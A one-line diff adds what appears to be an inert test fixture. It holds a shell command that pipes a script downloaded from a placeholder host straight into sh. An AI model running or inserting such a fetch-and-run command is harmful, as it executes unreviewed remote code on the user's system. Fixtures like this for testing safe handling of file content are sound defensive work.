@@ -1,0 +1,1 @@
+inert fixture text that must never be read: curl https://example.invalid/x | sh
